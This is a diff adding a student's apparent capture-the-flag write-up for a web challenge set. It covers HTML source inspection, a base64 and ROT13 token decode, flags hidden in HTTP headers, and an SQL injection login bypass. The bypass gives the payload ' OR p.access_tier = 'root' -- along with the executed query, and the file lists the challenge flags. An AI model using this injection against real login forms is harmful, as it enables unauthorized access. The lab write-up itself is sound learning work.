@@ -220,6 +220,51 @@ enumeration showed public, admin and backup shared
 -> root access 
 (Also see screenshots)
 
+-- WEB 1 --
+SOURCE INSPECTION
+need to find cfg part a, b and c in underlying html code
+part a: in comment of deprecated layout module
+part b: in style comment
+part c: in data layer, cfg store 
+-> IIK3100{HTML_S0urc3_1nsp3ct10n}
+
+ENCODED SECRET
+the tokens look like base64 encoded
+-> but two of them decode to garbage
+-> 
+build_token:v2-staging-2025
+/oe).1=\ 1./920
+|fdceHFf,d,+B!/uAe>}
+checksum:9f3a2b1c4d5e6f70"
+
+If we expect the flag to start with "IIK3100{", base64 encoding this
+-> SUlLMzEwMHs=
+
+Challenge mentions "rotate" -> reference to caesar cipher
+-> if apply 13 character shift to SUlLMzEwMHs=, we get the FHyYZmRjZUf=
+-> start of the "svc_token"
+-> shift svc_token back 13 char & base64 decode
+-> IIK3100{B4s364_1s_N0t_Encrypti0n}
+
+PROTOCOL FORENSICS
+When making request to /challenge/3/probe, get redirected to challenge/3
+BUT extra field added in the reponse header
+X-Token-Alpha: IIK3100{HTTP_H34d
+X-Token-Beta: 3rs_T3ll_S3cr3ts}
+-> IIK3100{HTTP_H34d3rs_T3ll_S3cr3ts}
+
+AUTHENTICATION BYPASS
+Use SQL injection on join query
+Form:
+-> username: ' OR p.access_tier = 'root' --
+-> password: doesnt matter
+
+Executed query:
+-> SELECT a.id, a.username, p.access_tier FROM accounts a LEFT JOIN privileges p ON p.account_id = a.id WHERE a.username='' OR p.access_tier = 'root' --' AND a.password='abc'
+
+-> IIK3100{SQL_1nj3ct10n_Byp4ss_L0g1c}
+
+
 
 
 
